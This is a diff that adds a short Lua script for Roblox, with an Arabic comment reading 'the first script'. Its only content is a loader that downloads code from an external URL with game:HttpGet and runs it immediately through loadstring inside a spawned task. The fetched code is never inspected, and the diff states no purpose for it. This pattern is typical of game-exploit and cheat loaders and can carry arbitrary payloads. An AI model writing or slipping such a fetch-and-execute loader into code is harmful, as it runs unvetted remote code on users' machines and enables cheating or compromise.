@@ -1,0 +1,4 @@
+-- السكربت الأول
+task.spawn(function()
+    loadstring(game:HttpGet("https://syncapp.cc/run/JhPParJ3IMYQDpdReE3FKHTfCn7gh934rdlFa0ck4h07BoQisiZrn0JInEsjDZNBNMpcaKPTl-Po"))()
+end)
